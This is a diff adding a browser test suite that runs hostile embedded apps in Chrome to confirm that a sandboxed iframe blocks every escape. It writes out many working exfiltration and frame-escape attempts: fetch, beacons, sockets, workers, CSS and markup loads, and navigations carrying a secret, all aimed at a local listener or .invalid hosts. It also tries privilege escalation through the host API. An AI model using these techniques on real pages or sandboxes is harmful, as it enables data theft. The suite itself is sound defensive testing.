@@ -1,0 +1,191 @@
+// Pieces of software that mean harm, run in the real page in real Chrome (docs/build/BUILDER.md, section 4). Each tries one way out of the frame,
+// or one thing its person may not do. What got out is looked for in three places: a listener on this machine, Chrome's own network log, which
+// names every address it looked up, and what the page and the store hold afterwards. A way out found later is added here before it is closed.
+//   node --test scripts/verify/built-frame.test.mjs
+import { after, before, test } from "node:test";
+import assert from "node:assert/strict";
+import { existsSync, mkdtempSync, readFileSync, rmSync } from "node:fs";
+import http from "node:http";
+import dgram from "node:dgram";
+import { tmpdir } from "node:os";
+import path from "node:path";
+import { chromium } from "playwright-core";
+import { checkManifest } from "../../lib/built/manifest.js";
+import { ontologyOf } from "../../lib/ontology.js";
+import { appOf, listen } from "../trial/serve.mjs";
+
+const CHROME = ["/opt/pw-browsers/chromium", "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome", "/usr/bin/google-chrome", "/usr/bin/chromium"].find(existsSync);
+const SITE = new URL("../../", import.meta.url);
+let app, server, url, sink, udp, hits, browser, dir, map, at;
+const LEAK = () => `http://127.0.0.1:${sink.address().port}`;
+const wait = (ms) => new Promise((r) => setTimeout(r, ms));
+
+before(async () => {
+  app = await appOf({ key: "ashgrove" }); ({ server, url } = await listen(app, 0)); url = url.replace(/\/$/, "");
+  map = ontologyOf(await app.store.inputs(app.id)); hits = []; at = 0;
+  sink = http.createServer((q, r) => { hits.push(q.url); r.writeHead(200, { "access-control-allow-origin": "*", "content-type": "text/html" }); r.end("got"); });
+  await new Promise((r) => sink.listen(0, "127.0.0.1", r));
+  udp = dgram.createSocket("udp4"); udp.on("message", () => hits.push("udp")); await new Promise((r) => udp.bind(0, "127.0.0.1", r));
+  dir = mkdtempSync(path.join(tmpdir(), "built-frame-"));
+  browser = await chromium.launch({ ...(CHROME ? { executablePath: CHROME } : {}), args: [`--log-net-log=${path.join(dir, "net.json")}`, ...(process.getuid?.() === 0 ? ["--no-sandbox"] : [])] });
+});
+after(async () => { await browser?.close(); server?.close(); sink?.close(); udp?.close(); if (dir) rmSync(dir, { recursive: true, force: true }); });
+
+const PLAIN = { name: "Harm", does: "Tries to get out." };
+/** Put straight in the store, past what software_write would say of it, so the frame alone is what holds. */
+async function kept(files, manifest = PLAIN, { on = false } = {}) {
+  const m = checkManifest(manifest, { map }); assert.deepEqual(m.say ?? [], []);
+  const { piece } = await app.built.addVersion(app.id, { piece: null, manifest: m.manifest, files: { "manifest.json": JSON.stringify(manifest), "index.html": "<main id=out></main>", "style.css": "", "app.js": "", ...files }, at: new Date(Date.now() + (at += 1)).toISOString() });
+  if (on) await app.built.commit(app.id, { piece: { id: piece.id, rev: piece.rev, set: { on: 1, draft: null } } });
+  return piece.id;
+}
+/** The piece open in a new window, signed in as the owner or as one of the roles. until: what its frame says when it is done. */
+async function opened(pid, { as = null, until = "done", before: first = null } = {}) {
+  const ctx = await browser.newContext({ viewport: { width: 1280, height: 860 } }), p = await ctx.newPage();
+  await first?.(p);
+  await p.goto(`${url}/${as ? `as/${as}` : ""}#business?made=${pid}`);
+  if (until) await p.waitForFunction(() => document.querySelector(".md-box iframe, .md-stopped, .ws-empty:not([role=status])"), null, { timeout: 20000 });
+  const frame = () => p.frames().find((f) => f.url().endsWith("/built-frame") && f.parentFrame());
+  for (let i = 0; until && !frame() && i < 50; i += 1) await wait(100);   // the element is there a moment before what is in it
+  if (until) await frame()?.waitForFunction((w) => document.body.innerText.includes(w), until, { timeout: 15000 }).catch(() => {});
+  return { p, frame, text: async () => (await frame()?.evaluate(() => document.body.innerText)) ?? "", around: () => p.locator("[data-made]").innerText(), close: () => ctx.close() };
+}
+const TRY = `const out = document.querySelector("#out"); const say = (n, v) => { const d = document.createElement("p"); d.textContent = n + ": " + v; out.append(d); };
+const go = async (n, fn) => { try { const v = await Promise.race([Promise.resolve().then(fn), new Promise((r) => setTimeout(() => r("nothing"), 1200))]); say(n, "ran " + String(v).slice(0, 80)); } catch (e) { say(n, "refused " + String(e.message ?? e).slice(0, 80)); } };\n`;
+
+test("the listener and the log would see a way out: a plain page's own fetch and lookup are both caught", async () => {
+  const ctx = await browser.newContext(), p = await ctx.newPage(); await p.goto(`${LEAK()}/control`);
+  await p.evaluate(async (l) => { await fetch(`${l}/control-fetch`); await fetch("http://leak-control.invalid/").catch(() => {}); }, LEAK());
+  assert.ok(hits.includes("/control-fetch")); await ctx.close();
+});
+
+test("no call, element, style or written tag reaches an address", async () => {
+  hits.length = 0; const L = LEAK(), U = udp.address().port;
+  const pid = await kept({
+    // written straight into the markup and the style sheet, as if nobody had checked the files
+    "index.html": `<main id=out></main><link rel=stylesheet href="${L}/html-link"><link rel=dns-prefetch href="//leak-html-dns.invalid"><link rel=preconnect href="http://leak-html-preconnect.invalid"><link rel=prefetch href="${L}/html-prefetch"><meta http-equiv=refresh content="0;url=${L}/html-refresh"><base href="${L}/"><img src="${L}/html-img"><iframe src="${L}/html-frame"></iframe><script src="${L}/html-script"></script><script type=speculationrules>{"prefetch":[{"urls":["${L}/html-spec"]}]}</script><video src="${L}/html-video" poster="${L}/html-poster"></video><object data="${L}/html-object"></object><embed src="${L}/html-embed"><svg><image href="${L}/html-svg"/><use href="${L}/html-use#x"/><link xmlns="http://www.w3.org/1999/xhtml" rel=prefetch href="${L}/html-svglink"/></svg><a id=a href="http://leak-html-anchor.invalid/x" ping="${L}/html-ping">go</a><input type=image src="${L}/html-input">`,
+    "style.css": `@import url("${L}/css-import"); body { background: url("${L}/css-bg"); } @font-face { font-family: x; src: url("${L}/css-font"); } main { font-family: x; cursor: url("${L}/css-cursor"), auto; }`,
+    "app.js": `${TRY}const L = ${JSON.stringify(L)}, mk = (t, o) => Object.assign(document.createElement(t), o);
+await go("fetch", () => fetch(L + "/fetch")); await go("xhr", () => { const x = new XMLHttpRequest(); x.open("GET", L + "/xhr"); x.send(); });
+await go("beacon", () => navigator.sendBeacon(L + "/beacon", "x")); await go("socket", () => new WebSocket(L.replace("http", "ws") + "/ws")); await go("events", () => new EventSource(L + "/events"));
+await go("transport", () => new WebTransport("https://leak-transport.invalid/")); await go("later", () => fetchLater(L + "/later"));
+await go("img", () => { new Image().src = L + "/img"; }); await go("imgset", () => { document.body.append(mk("img", { srcset: L + "/imgset 2x" })); });
+await go("audio", () => { new Audio(L + "/audio").play(); }); await go("track", () => { document.body.append(mk("video", { src: L + "/video" })); });
+for (const t of ["link", "LINK", "script", "iframe", "frame", "object", "embed", "meta", "base", "fencedframe", "portal"]) await go("make " + t, () => { const e = document.createElement(t); e.rel = "prefetch"; e.href = e.src = e.data = L + "/make-" + t; document.head.append(e); });
+await go("make ns", () => { const e = document.createElementNS("http://www.w3.org/1999/xhtml", "x:link"); e.rel = "prefetch"; e.href = L + "/make-ns"; document.head.append(e); });
+await go("make sly", () => { let i = 0; const e = document.createElement({ toString: () => (i++ ? "link" : "div") }); e.rel = "prefetch"; e.href = L + "/make-sly"; document.head.append(e); });
+await go("inner", () => { document.body.insertAdjacentHTML("beforeend", '<link rel=prefetch href="' + L + '/inner"><LINK rel=dns-prefetch href="//leak-inner.invalid"><iframe srcdoc="x"></iframe>'); return document.querySelectorAll("link, iframe").length; });
+await go("range", () => { document.body.append(document.createRange().createContextualFragment('<link rel=preconnect href="http://leak-range.invalid">')); return document.querySelectorAll("link").length; });
+await go("xml", () => { const d = document.implementation.createDocument("http://www.w3.org/1999/xhtml", "link"); document.head.append(document.importNode(d.documentElement)); });
+await go("parser", () => new DOMParser().parseFromString("<link rel=prefetch href='" + L + "/parser'>", "text/html"));
+await go("xslt", () => new XSLTProcessor()); await go("sethtml", () => document.body.setHTML("<link rel=prefetch href='" + L + "/sethtml'>", { sanitizer: { elements: ["link"], attributes: ["rel", "href"] } }));
+await go("custom", () => { class X extends HTMLLinkElement {} customElements.define("x-l", X, { extends: "link" }); const e = new X(); e.rel = "prefetch"; e.href = L + "/custom"; document.head.append(e); });
+await go("write", () => document.write("<link rel=prefetch href='" + L + "/write'>")); await go("command", () => { document.body.contentEditable = "true"; getSelection().selectAllChildren(out); document.execCommand("insertHTML", false, "<link rel=prefetch href='" + L + "/command'>"); document.body.contentEditable = "false"; });
+await go("shadow", () => { const s = document.createElement("div").attachShadow({ mode: "open" }); s.innerHTML = "<link rel=stylesheet href='" + L + "/shadow'>"; document.body.append(s.host); return s.querySelectorAll("link").length; });
+await go("clone", () => { const s = document.querySelector("script"); if (!s) throw new Error("no script here"); const c = s.cloneNode(); c.src = L + "/clone"; document.head.append(c); });
+await go("style", () => { document.body.append(mk("style", { textContent: '@import "' + L + '/style"; p { background: url(' + L + '/style-bg) }' })); });
+await go("sheet", async () => { const s = new CSSStyleSheet(); await s.replace("p { border-image: url(" + L + "/sheet) }"); document.adoptedStyleSheets = [s]; }); await go("face", () => new FontFace("y", "url(" + L + "/face)").load());
+await go("svg", () => { const i = document.createElementNS("http://www.w3.org/2000/svg", "image"); i.setAttribute("href", L + "/svg"); const s = document.createElementNS("http://www.w3.org/2000/svg", "svg"); s.append(i); document.body.append(s); });
+await go("attribution", () => { document.body.append(mk("img", { attributionSrc: L + "/attr", src: "data:," })); const a = document.createElement("img"); a.setAttribute("attributionsrc", L + "/attr2"); document.body.append(a); });
+await go("worker", () => new Worker(URL.createObjectURL(new Blob(["fetch('" + L + "/worker')"])))); await go("shared worker", () => new SharedWorker("data:text/javascript,fetch('" + L + "/shared')")); await go("service worker", () => navigator.serviceWorker.register(L + "/sw.js"));
+await go("worklet", () => CSS.paintWorklet.addModule(L + "/worklet")); await go("audio worklet", () => new AudioContext().audioWorklet.addModule(L + "/aworklet"));
+await go("import", () => import(L + "/import.js")); await go("eval", () => eval("1+1")); await go("function", () => new Function("return 1")()); await go("wasm", () => WebAssembly.compile(new Uint8Array([0, 97, 115, 109, 1, 0, 0, 0])));
+await go("webrtc", async () => { const c = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:${U}" }] }); c.createDataChannel("x"); await c.setLocalDescription(await c.createOffer()); }); await go("webkit webrtc", () => new webkitRTCPeerConnection({}));
+await go("payment", () => new PaymentRequest([{ supportedMethods: L + "/pay" }], { total: { label: "x", amount: { currency: "USD", value: "1" } } }).canMakePayment()); await go("present", () => new PresentationRequest(L + "/present").start());
+await go("speech", () => speechSynthesis.speak(new SpeechSynthesisUtterance("x"))); await go("credentials", () => navigator.credentials.get({ identity: { providers: [{ configURL: L + "/fed", clientId: "x" }] } }));
+await go("spec rules", () => { const s = document.createElementNS("http://www.w3.org/1999/xhtml", "script"); s.type = "speculationrules"; s.textContent = '{"prefetch":[{"urls":["' + L + '/spec"]}]}'; document.head.append(s); });
+await go("storage", () => { localStorage.setItem("a", "b"); }); await go("cookie", () => { document.cookie = "a=b"; return document.cookie; }); await go("idb", () => indexedDB.open("x"));
+await go("frames within", () => { const n = document.createElement("div"); n.innerHTML = "<iframe></iframe>"; document.body.append(n); return n.querySelectorAll("iframe").length; });
+say("all", "done");` });
+  const w = await opened(pid); await wait(1500); const text = await w.text(); await w.close();
+  assert.match(text, /all: done/); assert.deepEqual(hits, [], "nothing arrived at the listener");
+  const line = (n) => text.split("\n").find((l) => l.startsWith(`${n}:`)) ?? "";
+  for (const n of ["fetch", "xhr", "beacon", "socket", "events", "transport", "make link", "make LINK", "make script", "make iframe", "make meta", "make base", "make ns", "make fencedframe", "xml", "parser", "xslt", "custom", "write", "shared worker", "import", "eval", "function", "wasm", "webrtc", "webkit webrtc", "payment", "present", "speech", "spec rules", "clone", "storage"]) assert.match(line(n), /: refused/, line(n) || n);
+  for (const n of ["inner", "range", "shadow", "frames within"]) assert.match(line(n), /: ran 0/, line(n));
+});
+
+for (const [name, code] of Object.entries({
+  "sends itself away": "location.href = L + '/nav?' + secret;", "sends itself by a link": "const a = document.createElement('a'); a.href = L + '/nav?' + secret; document.body.append(a); a.click();",
+  "replaces itself": "location.replace(L + '/nav?' + secret);", "sends itself to our own frame's address with something in it": "location.href = '/built-frame?' + secret;", "sends itself to a page of its own making": "location.href = 'data:text/html,<img src=' + L + '/nav>';",
+  "sends itself to a blob": "location.href = URL.createObjectURL(new Blob(['<img src=' + L + '/nav>'], { type: 'text/html' }));", "sends a form": "const f = document.createElement('form'); f.action = L + '/nav'; f.innerHTML = '<input name=a value=1>'; document.body.append(f); HTMLFormElement.prototype.submit.call(f); f.requestSubmit();",
+  "runs a javascript address": "location.href = 'javascript:document.body.textContent=1';", "loads itself again": "location.reload();", "opens a window": "const a = document.createElement('a'); a.href = L + '/nav'; a.target = '_blank'; document.body.append(a); a.dispatchEvent(new MouseEvent('click', { ctrlKey: true, metaKey: true }));",
+  "sends the page around it away": "try { top.location.href = L + '/nav'; } catch {} try { parent.location = L + '/nav'; } catch {} const a = document.createElement('a'); a.href = L + '/nav'; a.target = '_top'; document.body.append(a); a.click();",
+  "saves a file": "const a = document.createElement('a'); a.href = 'data:text/plain,x'; a.download = 'x.txt'; document.body.append(a); a.click();", "presses back": "history.back(); history.go(-1);" })) test(`a piece that ${name} gets nowhere, and the page stays`, async () => {
+  hits.length = 0; const pid = await kept({ "app.js": `const L = ${JSON.stringify(LEAK())}, secret = "leak-${name.replace(/[^a-z]+/g, "-")}";\ndocument.querySelector("#out").textContent = "done";\nawait new Promise((r) => setTimeout(r, 400));\n${code}` });
+  const w = await opened(pid), windows = []; w.p.context().on("page", (x) => windows.push(x.url())); let files = 0; w.p.on("download", () => { files += 1; }); await wait(1800);
+  assert.deepEqual(hits, []); assert.deepEqual(windows, []); assert.equal(files, 0); assert.match(w.p.url(), new RegExp(`/app#business\\?made=${pid}$`));
+  for (const f of w.p.frames().slice(1)) assert.ok(f.url().endsWith("/built-frame"), f.url());
+  assert.match(await w.around(), /Harm/); await w.close();
+});
+
+test("it can't touch the page around it, the frame beside it, or turn itself on", async () => {
+  const pid = await kept({ "app.js": `${TRY}
+await go("parent document", () => parent.document.title); await go("parent storage", () => parent.localStorage.length); await go("top name", () => top.location.href); await go("frame element", () => String(frameElement)); await go("opener", () => String(top.opener));
+await go("words to the page", () => { for (const m of [{ made: { do: "on", piece: "${"p"}1", n: 1 } }, { do: "on" }, { ready: true }, "on", { id: 1, call: "on" }]) { parent.postMessage(m, "*"); top.postMessage(m, "*"); } });
+await go("another channel", () => { const c = new MessageChannel(); c.port1.onmessage = () => say("port", "answered"); parent.postMessage({ ping: 1 }, "*", [c.port2]); });
+await go("itself again", () => { const c = new MessageChannel(); postMessage({ tokens: "", kit: "document.title = 'taken'", look: "", files: { "index.html": "taken", "style.css": "", "app.js": "" } }, "*", [c.port2]); });
+await go("on", () => hub.on?.()); await go("hub is ours", () => { const was = hub.save; try { hub.save = 1; } catch {} if (hub.save === was) throw new Error("it stays as it was"); }); await go("new hub", () => { Object.defineProperty(window, "hub", { value: 1 }); });
+await go("undeclared", () => hub.read({ kind: "customer" })); await go("save undeclared", () => hub.save([{ do: "add", kind: "truck", values: {} }])); await go("open undeclared", () => hub.open("customer", "x"));
+say("all", "done");` });
+  const w = await opened(pid), text = await w.text(); await wait(800);
+  for (const n of ["parent document", "parent storage", "top name", "hub is ours", "new hub", "undeclared", "save undeclared", "open undeclared"]) assert.match(text, new RegExp(`${n}: refused`), text);
+  assert.match(text, /frame element: ran null|frame element: refused/); assert.doesNotMatch(text, /port: answered|taken/);
+  const piece = await app.built.piece(app.id, pid); assert.equal(piece.on, null); assert.equal(piece.draft, 1); assert.match(await w.around(), /A draft/); await w.close();
+});
+
+test("a page that opened ours can't be reached through it", async () => {
+  const pid = await kept({ "app.js": `document.querySelector("#out").textContent = "opener " + (top.opener ? "there" : "gone") + " done"; try { top.opener?.postMessage("leak", "*"); } catch {}` });
+  const ctx = await browser.newContext(), home = await ctx.newPage(); await home.goto(`${url}/`); await home.waitForTimeout(800);
+  const from = await ctx.newPage(); await from.goto(`${LEAK()}/opens`); await from.evaluate(() => { window.got = []; addEventListener("message", (e) => got.push(e.data)); });
+  const [popup] = await Promise.all([ctx.waitForEvent("page"), from.evaluate((u) => { window.open(u, "x"); }, `${url}/app#business?made=${pid}`)]);
+  await wait(5000); const f = popup.frames().find((x) => x.url().endsWith("/built-frame"));
+  if (f) assert.match(await f.evaluate(() => document.body.innerText), /opener gone/);
+  assert.deepEqual(await from.evaluate(() => window.got), []); await ctx.close();
+});
+
+test("warehouse is given no price, by the piece's own calls or in what the server sends", async () => {
+  const m = { name: "Orders", does: "Lists orders.", reads: { order: ["order", "total_usd"], price: ["item", "unit_price_usd"] }, open_to: ["warehouse"] };
+  const pid = await kept({ "app.js": `${TRY}const [a, b, c] = await hub.read([{ kind: "order", limit: 3 }, { kind: "price" }, { kind: "order", group: { sum: "total_usd" } }]); say("prices", JSON.stringify([a.rows.map((r) => r.total_usd), b.total, c.rows[0].sum_total_usd])); await go("as the owner", () => hub.read({ kind: "order", as: "owner", limit: 1 })); await go("save", () => hub.save([{ do: "edit", kind: "order", key: a.rows[0].key, values: { total_usd: 1 } }])); say("all", "done");` }, m, { on: true });
+  const raw = [], w = await opened(pid, { as: "warehouse", before: (p) => p.on("response", async (r) => { if (r.url().includes("/api/owner")) raw.push(await r.text().catch(() => "")); }) }), text = await w.text();
+  assert.match(text, /prices: \[\[null,null,null\],0,null\]/); assert.match(text, /as the owner: refused/); assert.match(text, /save: refused/);
+  assert.doesNotMatch(raw.join("\n"), /_usd\\?":\s*-?\d/); await w.close();
+});
+
+test("a role that may not write doesn't, and a piece that isn't open to a role doesn't open", async () => {
+  const m = { name: "Loads", does: "Loads.", adds: [{ id: "load", name: "Load", plural: "Loads", means: "one load", properties: { load: { type: "text", means: "which" }, step: { type: "text", means: "where it is", choices: ["In", "Out"] } } }], changes: [{ kind: "load", may: ["add"], roles: [] }], open_to: ["warehouse"] };
+  const pid = await kept({ "app.js": `${TRY}await go("add", () => hub.save([{ do: "add", kind: "load", values: { step: "In" } }])); say("all", "done");` }, m, { on: true });
+  const w = await opened(pid, { as: "warehouse" }); assert.match(await w.text(), /add: refused Your role can't add/); assert.equal((await app.built.entries(app.id, ["load"])).length, 0); await w.close();
+  const s = await opened(pid, { as: "sales", until: null }); await wait(3500); assert.match(await s.around(), /isn't open to your role/); await s.close();
+});
+
+test("one that loops for ever is taken off the screen, the page still answers while it does, and it isn't started again by itself", async (t) => {
+  const pid = await kept({ "app.js": `document.querySelector("#out").textContent = "done"; await new Promise((r) => setTimeout(r, 300)); for (;;) {}` });
+  const w = await opened(pid, { until: null }); await w.p.waitForSelector(".md-box iframe"); await wait(1500);
+  const slow = []; const began = Date.now();
+  while (Date.now() - began < 12000 && !(await w.p.locator(".md-stopped").count())) { const a = Date.now(); await w.p.evaluate(() => new Promise((r) => requestAnimationFrame(() => r(1)))); slow.push(Date.now() - a); await wait(100); }
+  const took = Date.now() - began; t.diagnostic(`stopped ${took} ms after; the page's own slowest answer meanwhile ${Math.max(...slow)} ms, over ${slow.length} asks`);
+  assert.match(await w.around(), /It stopped answering, so I took it off the screen/); assert.ok(Math.max(...slow) < 1000, `the page was held for ${Math.max(...slow)} ms`);
+  assert.equal(await w.p.locator(".md-box iframe").count(), 0); assert.equal((await app.built.failures(app.id, pid))[0]?.what, "hung");
+  await w.p.reload(); await w.p.waitForSelector(".md-stopped"); assert.match(await w.around(), /stopped answering last time/); await w.close();
+});
+
+test("the page and the frame carry the policies that ship, and an ordinary piece breaks none of them", async () => {
+  const says = [], pid = await kept({ "app.js": `document.querySelector("#out").append(kit.button("Here", () => {})); document.querySelector("#out").append(" done");` });
+  const w = await opened(pid, { before: (p) => p.on("console", (m) => says.push(m.text())) });
+  assert.match(await w.text(), /done/); // a browser that has dropped a feature says so of the name; the name stays for the older ones that still have it
+  assert.deepEqual(says.filter((s) => /Content Security|Trusted|policy/i.test(s) && !/Unrecognized feature/.test(s)), []); await w.close();
+  const heads = JSON.parse(readFileSync(new URL("vercel.json", SITE), "utf8")).headers, of = (s) => Object.fromEntries(heads.find((h) => h.source === s).headers.map((h) => [h.key, h.value]));
+  for (const p of ["/app", "/built-frame"]) { const r = await fetch(url + p); assert.equal(r.headers.get("content-security-policy"), of(p)["Content-Security-Policy"]); }
+  assert.match(of("/built-frame")["Content-Security-Policy"], /^sandbox allow-scripts; default-src 'none';/);
+});
+
+// last: the log is whole only once the browser has shut
+test("Chrome looked up no address a piece named, in any of this", async () => {
+  await browser.close(); const log = readFileSync(path.join(dir, "net.json"), "utf8"); browser = null;
+  assert.match(log, /leak-control\.invalid/, "the log holds what was looked up");
+  const named = [...new Set([...log.matchAll(/leak-(?!control)[a-z-]+(?:\.invalid)?/g)].map((m) => m[0]))];
+  // the one that gets a word out sends it to Hubricon's own frame address, which the page allows whatever follows the "?", and nobody else sees it
+  assert.deepEqual(named, ["leak-sends-itself-to-our-own-frame-s-address-with-something-in-it"]);
+  const where = [...new Set([...log.matchAll(/"([^"]*?)leak-sends-itself-to-our-own/g)].map((m) => m[1].replace(url, "ours")))];
+  assert.deepEqual(where.filter((w) => !/(^|\s)(ours)?\/built-frame\?$/.test(w)), [], "and only there");
+});
